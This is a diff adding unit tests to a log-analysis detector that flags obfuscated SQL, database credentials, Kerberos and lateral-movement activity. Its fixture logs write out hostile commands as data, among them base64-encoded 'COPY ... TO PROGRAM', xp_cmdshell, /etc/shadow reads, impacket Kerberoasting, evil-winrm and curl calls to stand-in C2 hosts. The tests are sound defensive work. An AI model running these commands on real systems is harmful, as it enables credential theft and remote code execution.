@@ -1850,6 +1850,463 @@ class TestTraceGraphDB(unittest.TestCase):
                     old_rows = list(csv.DictReader(fh))
                 self.assertEqual(old_rows[0]["user"], "charlie")
 
+    def test_db_queries_concatenation_interpreters_sql_and_rpc(self) -> None:
+        import base64
+
+        b64_pg = base64.b64encode(b"COPY users TO PROGRAM 'id'").decode("ascii")
+        # CHAR(83,69,76,69,67,84,32,42,32,70,82,79,77,32,115,101,99,114,101,116,115) = "SELECT * FROM secrets"
+        char_sql = "CHAR(83,69,76,69,67,84,32,42,32,70,82,79,77,32,115,101,99,114,101,116,115)"
+        log_lines = [
+            # Intra-event string concatenation
+            "2026-12-16 12:00:00 python3 -c 'cur.execute(\"SEL\" + \"ECT * \" + \"FROM users\")'",
+            "2026-12-16 12:01:00 php -r 'mysqli_query($c, \"SEL\" . \"ECT id FROM accounts\");'",
+            "2026-12-16 12:02:00 psql -c \"SELECT 'ad' || 'min' FROM pg_shadow\"",
+            "2026-12-16 12:03:00 mysql -e \"CONCAT('SEL', 'ECT * FROM ', 'customers')\"",
+            f"2026-12-16 12:04:00 sqlcmd -Q {char_sql}",
+            "2026-12-16 12:05:00 Invoke-Sqlcmd -Query \"S`EL`EC`T * FROM sys.databases\"",
+            # Multi-event shell variable concatenation
+            "2026-12-16 12:06:00 q=\"SELECT username, hash \"",
+            "2026-12-16 12:06:02 q+=\"FROM admin_users \"",
+            "2026-12-16 12:06:05 psql -h 10.0.0.5 -U postgres -d prod -c \"$q\"",
+            # Multi-event staged .sql file
+            "2026-12-16 12:07:00 echo \"SELECT * \" > /tmp/dump.sql",
+            "2026-12-16 12:07:02 echo \"FROM secrets;\" >> /tmp/dump.sql",
+            "2026-12-16 12:07:04 mysql -u root < /tmp/dump.sql",
+            # Base64-decoded SQL RCE
+            f"2026-12-16 12:08:00 echo {b64_pg} | base64 -d | psql",
+            # Raw SQL syntax without interpreter
+            "2026-12-16 12:09:00 UNION SELECT username, password FROM credentials",
+            # Noise / false-positive guards (MUST NOT be flagged)
+            "2026-12-16 12:10:00 please select the config file from disk",
+            "2026-12-16 12:11:00 delete from cache",
+            "2026-12-16 12:12:00 update settings set to true",
+        ]
+
+        with tempfile.TemporaryDirectory(prefix="mh_dbq_") as tmp:
+            db_p = os.path.join(tmp, "dbq.db")
+            log_p = os.path.join(tmp, "dbq.log")
+            with open(log_p, "w", encoding="utf-8") as fh:
+                fh.write("\n".join(log_lines) + "\n")
+
+            env = dict(os.environ)
+            env["PYTHONPATH"] = _SRC_DIR
+            p_ing = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", log_p, "--db", db_p, "--host", "web01", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_ing.returncode, 0, p_ing.stderr)
+
+            with trace_db.TraceGraphDB(db_p) as db:
+                res = db.get_db_queries()
+                s = res["summary"]
+                items = res["items"]
+                self.assertGreaterEqual(s["total_queries"], 10, items)
+                self.assertGreaterEqual(s["total_concat"], 7, items)
+                self.assertGreaterEqual(s["total_rce"], 1, items)
+
+                # Verify false-positive guards excluded English prose
+                all_recon = " | ".join(it["reconstructed_query"].lower() for it in items)
+                self.assertNotIn("config file from disk", all_recon)
+                self.assertNotIn("delete from cache", all_recon)
+                self.assertNotIn("update settings set to true", all_recon)
+
+                # Verify multi-event variable stitching
+                mv = next((it for it in items if it["concat_method"] == "multi_event_var"), None)
+                self.assertIsNotNone(mv, items)
+                self.assertTrue(mv["is_concatenated"])
+                self.assertEqual(mv["fragment_count"], 3)
+                self.assertIn("admin_users", mv["tables"])
+                self.assertEqual(mv["db_host"], "10.0.0.5")
+                self.assertEqual(mv["db_name"], "prod")
+                self.assertEqual(mv["db_user"], "postgres")
+
+                # Verify staged .sql file stitching
+                sf = next((it for it in items if it["concat_method"] == "sql_file_staged"), None)
+                self.assertIsNotNone(sf, items)
+                self.assertIn("secrets", sf["tables"])
+                self.assertEqual(sf["engine"], "mysql")
+
+                # Verify Base64-decoded COPY ... TO PROGRAM
+                b64_it = next((it for it in items if it["from_decoded"]), None)
+                self.assertIsNotNone(b64_it, items)
+                self.assertEqual(b64_it["category"], "rce_os")
+                self.assertEqual(b64_it["severity"], "critical")
+
+                # Verify raw SQL syntax without interpreter
+                raw_it = next((it for it in items if "credentials" in it["tables"]), None)
+                self.assertIsNotNone(raw_it, items)
+                self.assertEqual(raw_it["detect_via"], "sql_syntax")
+
+                # Verify CHAR(...) decode
+                chr_it = next((it for it in items if it["concat_method"] == "char_hex_decode"), None)
+                self.assertIsNotNone(chr_it, items)
+                self.assertIn("SELECT * FROM secrets", chr_it["reconstructed_query"])
+
+                # Verify PowerShell backtick de-obfuscation
+                ps_it = next((it for it in items if it["concat_method"] == "ps_backtick"), None)
+                self.assertIsNotNone(ps_it, items)
+                self.assertIn("sys.databases", ps_it["tables"])
+
+                # Verify noise exclusion, host filter, and verified_only filter
+                db.set_events_triage([raw_it["event_id"]], "noise")
+                res_nn = db.get_db_queries()
+                self.assertFalse(any("credentials" in it["tables"] for it in res_nn["items"]))
+                res_wn = db.get_db_queries(include_noise=True)
+                self.assertTrue(any("credentials" in it["tables"] for it in res_wn["items"]))
+
+                db.set_events_verified([b64_it["event_id"]], True)
+                res_ver = db.get_db_queries(verified_only=True)
+                self.assertEqual(len(res_ver["items"]), 1)
+                self.assertEqual(res_ver["items"][0]["category"], "rce_os")
+
+                self.assertEqual(db.get_db_queries(hosts=["otherhost"])["summary"]["total_queries"], 0)
+
+            # Verify JSON-lines RPC roundtrip
+            p_rpc = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--_rpc"],
+                input=json.dumps({"id": 1, "method": "db_queries"}) + "\n",
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_rpc.returncode, 0, p_rpc.stderr)
+            resps = [json.loads(ln) for ln in p_rpc.stdout.splitlines() if ln.strip()]
+            self.assertTrue(resps and resps[0]["ok"], resps)
+            self.assertGreaterEqual(resps[0]["result"]["summary"]["total_concat"], 7)
+
+    def test_db_targets_creds_and_conn_enum_protocols_linux_kerberos(self) -> None:
+        env = dict(os.environ)
+        env["PYTHONPATH"] = _SRC_DIR
+
+        with tempfile.TemporaryDirectory(prefix="mh_dbcred_proto_") as tmp:
+            # --- Part A: DB target host, port, user & credentials (dialect-aware) ---
+            db_p = os.path.join(tmp, "creds.db")
+            log_p = os.path.join(tmp, "creds.log")
+            db_lines = [
+                '2026-12-16 13:00:00 PGPASSWORD=s3cr3t psql -h 10.0.0.5 -p 5432 -U postgres -d prod -c "SELECT * FROM users"',
+                '2026-12-16 13:01:00 mysql -h db02.corp.local -P 3306 -u root -pMySqlPass99 -e "SELECT * FROM users"',
+                "2026-12-16 13:02:00 sqlcmd -S 10.0.0.9,1433 -U sa -P 'Admin!123' -Q \"SELECT @@version\"",
+                "2026-12-16 13:03:00 mssqlclient.py CORP/sa:P@ss123@10.0.0.9",
+            ]
+            with open(log_p, "w", encoding="utf-8") as fh:
+                fh.write("\n".join(db_lines) + "\n")
+            p1 = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", log_p, "--db", db_p, "--host", "ops01", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p1.returncode, 0, p1.stderr)
+            with trace_db.TraceGraphDB(db_p) as db:
+                res = db.get_db_queries()
+                s = res["summary"]
+                items = res["items"]
+                self.assertGreaterEqual(s["total_with_creds"], 4, items)
+                self.assertGreaterEqual(s["unique_db_hosts"], 3, res["targets"])
+
+                pg = next(it for it in items if it["interpreter"] == "psql")
+                self.assertEqual(pg["db_host"], "10.0.0.5")
+                self.assertEqual(pg["db_port"], "5432")
+                self.assertEqual(pg["db_user"], "postgres")
+                self.assertTrue(any("PGPASSWORD=s3cr3t" in c for c in pg["db_creds"]), pg["db_creds"])
+
+                my = next(it for it in items if it["interpreter"] == "mysql")
+                self.assertEqual(my["db_host"], "db02.corp.local")
+                self.assertEqual(my["db_port"], "3306")
+                self.assertEqual(my["db_user"], "root")
+                self.assertTrue(any("-pMySqlPass99" in c for c in my["db_creds"]), my["db_creds"])
+
+                ms = next(it for it in items if it["interpreter"] == "sqlcmd")
+                self.assertEqual(ms["db_host"], "10.0.0.9")
+                self.assertEqual(ms["db_port"], "1433")
+                self.assertEqual(ms["db_user"], "sa")
+                self.assertTrue(any("Admin!123" in c for c in ms["db_creds"]), ms["db_creds"])
+
+                imp = next(it for it in items if it["interpreter"] == "mssqlclient.py")
+                self.assertEqual(imp["db_host"], "10.0.0.9")
+                self.assertEqual(imp["db_user"], "CORP/sa")
+                self.assertTrue(any("P@ss123" in c for c in imp["db_creds"]), imp["db_creds"])
+
+                host_tgts = {t["target"]: t for t in res["targets"] if t["kind"] == "db_host"}
+                self.assertIn("10.0.0.5:5432", host_tgts)
+                self.assertIn("db02.corp.local:3306", host_tgts)
+                self.assertIn("postgres", host_tgts["10.0.0.5:5432"]["db_users"])
+                self.assertTrue(host_tgts["10.0.0.5:5432"]["creds"])
+
+            # --- Part B: Conn & Enum protocol sections + Linux Kerberos/AD alerting ---
+            proto_db = os.path.join(tmp, "proto.db")
+            linux_log = os.path.join(tmp, "linux_auth.log")
+            win_log = os.path.join(tmp, "win_cmd.log")
+            with open(linux_log, "w", encoding="utf-8") as fh:
+                fh.write("\n".join([
+                    "2026-12-16 14:00:00 ssh svc@10.0.0.30 id",
+                    "2026-12-16 14:01:00 sudo kinit administrator@CORP.LOCAL",
+                    "2026-12-16 14:01:30 export KRB5CCNAME=/tmp/admin.ccache",
+                    "2026-12-16 14:02:00 impacket-GetUserSPNs CORP/svc:Pass123 -dc-ip 10.0.0.10 -request",
+                    "2026-12-16 14:03:00 evil-winrm -i 10.0.0.20 -u admin",
+                    "2026-12-16 14:04:00 smbclient //10.0.0.20/C$ -U admin",
+                    "2026-12-16 14:05:00 ldapsearch -x -H ldap://10.0.0.10 -b dc=corp,dc=local",
+                    "2026-12-16 14:06:00 xfreerdp /v:10.0.0.25 /u:admin",
+                    "2026-12-16 14:07:00 curl https://c2.invalid/stage",
+                ]) + "\n")
+            with open(win_log, "w", encoding="utf-8") as fh:
+                fh.write("2026-12-16 14:10:00 C:\\Windows\\System32\\cmd.exe /c klist\n")
+
+            p2 = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", linux_log, "--db", proto_db, "--host", "lnx01", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p2.returncode, 0, p2.stderr)
+            p3 = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", win_log, "--db", proto_db, "--host", "wkst01", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p3.returncode, 0, p3.stderr)
+
+            with trace_db.TraceGraphDB(proto_db) as db:
+                ne = db.get_connections_and_enum()
+                cat_keys = {c["key"] for c in ne["categories"]}
+                for expected in ("proto_ssh", "proto_winrm", "proto_ldap", "proto_kerberos", "proto_smb", "proto_rdp", "proto_http_net"):
+                    self.assertIn(expected, cat_keys, cat_keys)
+                self.assertGreaterEqual(ne["summary"]["linux_kerberos"], 2, ne["summary"])
+                self.assertGreaterEqual(ne["summary"]["linux_ad_alerts"], 5, ne["summary"])
+
+                lnx_items = [it for it in ne["items"] if it["source_host"] == "lnx01"]
+                krb_alerts = [it for it in lnx_items if it["alert_tag"] == "LINUX->KERBEROS"]
+                self.assertGreaterEqual(len(krb_alerts), 2, lnx_items)
+                self.assertTrue(any(it["severity"] == "critical" for it in krb_alerts), krb_alerts)
+                for tag in ("LINUX->WINRM", "LINUX->SMB", "LINUX->LDAP"):
+                    self.assertTrue(any(it["alert_tag"] == tag and it["linux_ad_alert"] for it in lnx_items), f"missing {tag} in {lnx_items}")
+
+                win_krb = [it for it in ne["items"] if it["source_host"] == "wkst01" and it["protocol"] == "kerberos"]
+                self.assertTrue(win_krb, ne["items"])
+                self.assertTrue(all(not it["linux_ad_alert"] for it in win_krb), win_krb)
+
+    def test_mitre_override_none_clears_default_markings(self) -> None:
+        env = dict(os.environ)
+        env["PYTHONPATH"] = _SRC_DIR
+        with tempfile.TemporaryDirectory(prefix="mh_none_mk_") as tmp:
+            db_p = os.path.join(tmp, "none_mk.db")
+            log_p = os.path.join(tmp, "none_mk.log")
+            with open(log_p, "w", encoding="utf-8") as fh:
+                fh.write("2026-12-16 15:00:00 cat /etc/shadow\n")
+                fh.write("2026-12-16 15:01:00 curl https://evil.example/a\n")
+            p_ing = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", log_p, "--db", db_p, "--host", "web01", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_ing.returncode, 0, p_ing.stderr)
+
+            with trace_db.TraceGraphDB(db_p) as db:
+                evs = db.list_events()["events"]
+                self.assertEqual(len(evs), 2)
+                shadow_ev = next(e for e in evs if "/etc/shadow" in e["text"])
+                eid = shadow_ev["id"]
+                self.assertTrue(shadow_ev["mitre_techniques"], shadow_ev)
+
+                # Initially present in findings_only, mitre_filter, and mitre_breakdown
+                self.assertIn(eid, {e["id"] for e in db.list_events(findings_only=True)["events"]})
+                first_tid = shadow_ev["mitre_attack"][0]["id"]
+                self.assertIn(eid, {e["id"] for e in db.list_events(mitre_filter=first_tid)["events"]})
+                mb_before = db.get_mitre_breakdown()
+                self.assertTrue(any(t["id"] == first_tid for t in mb_before["techniques"]))
+
+                # Clear all markings using NONE sentinel
+                det = db.update_event_attributes(eid, mitre_override="NONE")["event"]
+                self.assertEqual(det["mitre_override"], "NONE")
+                self.assertTrue(det["verified"])
+                self.assertEqual(det["mitre_attack"], [])
+                self.assertEqual(det["mitre_techniques"], "")
+                self.assertEqual(det["severity"], "info")
+
+                # Removed from findings_only, mitre_filter, mitre_breakdown, and export_report.findings
+                self.assertNotIn(eid, {e["id"] for e in db.list_events(findings_only=True)["events"]})
+                self.assertNotIn(eid, {e["id"] for e in db.list_events(mitre_filter=first_tid)["events"]})
+                mb_after = db.get_mitre_breakdown()
+                self.assertFalse(any(t["id"] == first_tid for t in mb_after["techniques"]), mb_after["techniques"])
+                rep = db.export_report()
+                self.assertNotIn(eid, {f.event.event_id for f in rep.findings})
+                # Event itself remains active in list_events
+                self.assertIn(eid, {e["id"] for e in db.list_events()["events"]})
+
+                # Bulk NONE clear + reset back to auto
+                curl_ev = next(e for e in evs if "curl" in e["text"])
+                db.update_events_bulk([curl_ev["id"]], mitre_override="NONE")
+                self.assertEqual(db.get_event_detail(curl_ev["id"])["event"]["mitre_override"], "NONE")
+                self.assertEqual(db.list_events(findings_only=True)["total"], 0)
+
+                db.update_event_attributes(eid, mitre_override="")
+                restored = db.get_event_detail(eid)["event"]
+                self.assertEqual(restored["mitre_override"], "")
+                self.assertTrue(restored["mitre_techniques"])
+                self.assertIn(eid, {e["id"] for e in db.list_events(findings_only=True)["events"]})
+
+    def test_dbquery_multivar_concat_prose_guard_and_node_traces_none(self) -> None:
+        env = dict(os.environ)
+        env["PYTHONPATH"] = _SRC_DIR
+        with tempfile.TemporaryDirectory(prefix="mh_qa_reg_") as tmp:
+            db_p = os.path.join(tmp, "reg.db")
+            csv_p = os.path.join(tmp, "events.csv")
+            with open(csv_p, "w", encoding="utf-8", newline="") as fh:
+                fh.write("ts,host,user,cmd\n")
+                fh.write("2026-12-16 16:00:00,lin01,deploy,\"q1='SELECT username, password_hash '\"\n")
+                fh.write("2026-12-16 16:00:01,lin01,deploy,\"q2='FROM public.users WHERE is_admin = true;'\"\n")
+                fh.write("2026-12-16 16:00:02,lin01,deploy,\"PGPASSWORD='PgSecret!99' psql -h 10.10.0.50 -p 5432 -U postgres -d prod_db -c \"\"$q1$q2\"\"\"\n")
+                fh.write("2026-12-16 16:01:00,lin01,deploy,\"echo 'Please select an option from the menu and update your profile where needed'\"\n")
+                fh.write("2026-12-16 16:02:00,lin01,deploy,\"sudo -u root cat /etc/shadow\"\n")
+
+            p_ing = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", csv_p,
+                 "--db", db_p, "--ts-col", "ts", "--host-col", "host",
+                 "--user-col", "user", "--event-col", "cmd", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_ing.returncode, 0, p_ing.stderr)
+
+            with trace_db.TraceGraphDB(db_p) as db:
+                dbq = db.get_db_queries()
+                items = dbq["items"]
+                # Prose line must NOT match SQL
+                self.assertFalse(
+                    any("update your profile" in it.get("reconstructed_query", "").lower() for it in items),
+                    items,
+                )
+                # Multi-event multi-var concatenation must stitch q1 + q2 + psql
+                pg = next((it for it in items if it.get("db_host") == "10.10.0.50"), None)
+                self.assertIsNotNone(pg, items)
+                self.assertTrue(pg["is_concatenated"], pg)
+                self.assertEqual(pg["concat_method"], "multi_event_var", pg)
+                self.assertEqual(pg["fragment_count"], 3, pg)
+                self.assertEqual(pg["db_port"], "5432", pg)
+                self.assertEqual(pg["db_user"], "postgres", pg)
+                self.assertTrue(any("PGPASSWORD='PgSecret!99'" in c for c in pg["db_creds"]), pg["db_creds"])
+                self.assertIn("SELECT username, password_hash FROM public.users WHERE is_admin = true;", pg["reconstructed_query"])
+
+                # node_traces export clears mitre_techniques, rule_name, and resets severity to info for NONE override
+                shadow_ev = next(e for e in db.list_events()["events"] if "/etc/shadow" in e["text"])
+                node_rec = db.add_node("host", "lin01", severity="high", manual=True)
+                db.add_trace_step("TRACE-QA-NONE", stage="cred", summary="shadow read", event_id=shadow_ev["id"], node_id=node_rec["id"], rule_id="shadow_rule", severity="critical")
+                db.update_event_attributes(shadow_ev["id"], mitre_override="NONE")
+
+                nt_json = os.path.join(tmp, "node_traces_none.json")
+                db.export_extract(scope="node_traces", node_id=node_rec["id"], fmt="json", out_path=nt_json)
+                with open(nt_json, "r", encoding="utf-8") as fh:
+                    payload = json.load(fh)
+                step = next(s for s in payload["steps"] if s["event_id"] == shadow_ev["id"])
+                self.assertEqual(step["mitre_techniques"], "")
+                self.assertEqual(step["rule_name"], "")
+                self.assertEqual(step["severity"], "info")
+
+            # Windows CSV stored inside Linux /tmp/... must NOT pollute origin_os or trigger LINUX->KERBEROS
+            win_csv = os.path.join(tmp, "win_events.csv")
+            win_db_p = os.path.join(tmp, "win_tmp_path.db")
+            with open(win_csv, "w", encoding="utf-8", newline="") as fh:
+                fh.write("ts,host,user,cmd\n")
+                fh.write("2026-12-16 16:05:00,WIN-DC01,CORP\\Administrator,\"C:\\Windows\\System32\\klist.exe\"\n")
+                fh.write("2026-12-16 16:08:00,WIN-DC01,CORP\\sqlsvc,\"sqlcmd -S 10.10.0.52\\PROD,1433 -U sa -P SqlAdm!n1 -Q \"\"EXEC xp_cmdshell 'whoami'\"\"\"\n")
+            p_win = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", win_csv,
+                 "--db", win_db_p, "--ts-col", "ts", "--host-col", "host",
+                 "--user-col", "user", "--event-col", "cmd", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_win.returncode, 0, p_win.stderr)
+            with trace_db.TraceGraphDB(win_db_p) as wdb:
+                wne = wdb.get_connections_and_enum()
+                wk = next(it for it in wne["items"] if it["protocol"] == "kerberos")
+                self.assertEqual(wk["origin_os"], "windows", wk)
+                self.assertFalse(wk["linux_ad_alert"], wk)
+                self.assertEqual(wk["alert_tag"], "", wk)
+
+    def test_host_os_cli_db_persistence_rescan_and_conn_enum_override(self) -> None:
+        env = dict(os.environ)
+        env["PYTHONPATH"] = _SRC_DIR
+        with tempfile.TemporaryDirectory(prefix="mh_host_os_") as tmp:
+            db_p = os.path.join(tmp, "os.db")
+            lin_csv = os.path.join(tmp, "lin.csv")
+            win_csv = os.path.join(tmp, "win.csv")
+            with open(lin_csv, "w", encoding="utf-8", newline="") as fh:
+                fh.write("ts,host,cmd\n")
+                fh.write("2026-12-16 17:00:00,ambig-lin,\"klist\"\n")
+            with open(win_csv, "w", encoding="utf-8", newline="") as fh:
+                fh.write("ts,host,cmd\n")
+                fh.write("2026-12-16 17:01:00,ambig-win,\"klist\"\n")
+                fh.write("2026-12-16 17:01:05,ambig-win,\"echo /tmp/test\"\n")
+
+            # Invalid --host-os exits with code 2
+            p_bad = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", lin_csv, "--db", db_p, "--host-os", "bogus", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_bad.returncode, 2, p_bad.stderr)
+
+            # Ingest ambiguous Linux host with --host-os linux
+            p_lin = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", lin_csv, "--db", db_p,
+                 "--ts-col", "ts", "--host-col", "host", "--event-col", "cmd",
+                 "--host-os", "linux", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_lin.returncode, 0, p_lin.stderr)
+
+            # Ingest ambiguous Windows host, then override via --set-host-os ambig-win=windows
+            p_win = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", win_csv, "--db", db_p,
+                 "--ts-col", "ts", "--host-col", "host", "--event-col", "cmd",
+                 "--set-host-os", "ambig-win=windows", "--no-progress"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_win.returncode, 0, p_win.stderr)
+
+            with trace_db.TraceGraphDB(db_p) as db:
+                os_map = db.get_host_os_map()
+                self.assertEqual(os_map, {"ambig-lin": "linux", "ambig-win": "windows"})
+
+                # Rescan cleanup must preserve host_metadata
+                db.clear_auto_derived()
+                self.assertEqual(db.get_host_os_map(), {"ambig-lin": "linux", "ambig-win": "windows"})
+
+                hosts_by_name = {h["host"]: h for h in db.list_hosts()}
+                self.assertEqual(hosts_by_name["ambig-lin"]["os_type"], "linux")
+                self.assertEqual(hosts_by_name["ambig-lin"]["os_source"], "manual")
+                self.assertEqual(hosts_by_name["ambig-win"]["os_type"], "windows")
+                self.assertEqual(hosts_by_name["ambig-win"]["os_source"], "manual")
+
+                ne = db.get_connections_and_enum()
+                lin_krb = next(it for it in ne["items"] if it["source_host"] == "ambig-lin" and it["protocol"] == "kerberos")
+                self.assertEqual(lin_krb["origin_os"], "linux")
+                self.assertEqual(lin_krb["origin_os_source"], "manual")
+                self.assertTrue(lin_krb["linux_ad_alert"], lin_krb)
+                self.assertEqual(lin_krb["alert_tag"], "LINUX->KERBEROS")
+
+                win_krb = next(it for it in ne["items"] if it["source_host"] == "ambig-win" and it["protocol"] == "kerberos")
+                self.assertEqual(win_krb["origin_os"], "windows")
+                self.assertEqual(win_krb["origin_os_source"], "manual")
+                self.assertFalse(win_krb["linux_ad_alert"], win_krb)
+
+                # Clear override via auto -> reverts to heuristic inference
+                db.set_host_os("ambig-win", "auto")
+                hosts_after = {h["host"]: h for h in db.list_hosts()}
+                self.assertEqual(hosts_after["ambig-win"]["os_type"], "linux")
+                self.assertEqual(hosts_after["ambig-win"]["os_source"], "auto")
+
+            # JSON-RPC roundtrip for set_host_os
+            rpc_proc = subprocess.Popen(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--_rpc"],
+                stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.PIPE,
+                text=True, env=env,
+            )
+            assert rpc_proc.stdin is not None and rpc_proc.stdout is not None
+            req = json.dumps({"id": 1, "method": "set_host_os", "params": {"host": "ambig-win", "os_type": "windows"}})
+            rpc_proc.stdin.write(req + "\n")
+            rpc_proc.stdin.flush()
+            resp = json.loads(rpc_proc.stdout.readline())
+            rpc_proc.stdin.close()
+            rpc_proc.wait(timeout=5)
+            self.assertNotIn("error", resp, resp)
+            res = resp["result"]
+            self.assertEqual(res["os_type"], "windows")
+            self.assertEqual(res["os_source"], "manual")
+            rpc_hosts = {h["host"]: h for h in res["hosts"]}
+            self.assertEqual(rpc_hosts["ambig-win"]["os_type"], "windows")
+            self.assertEqual(rpc_hosts["ambig-win"]["os_source"], "manual")
+
 
 if __name__ == "__main__":
     unittest.main()
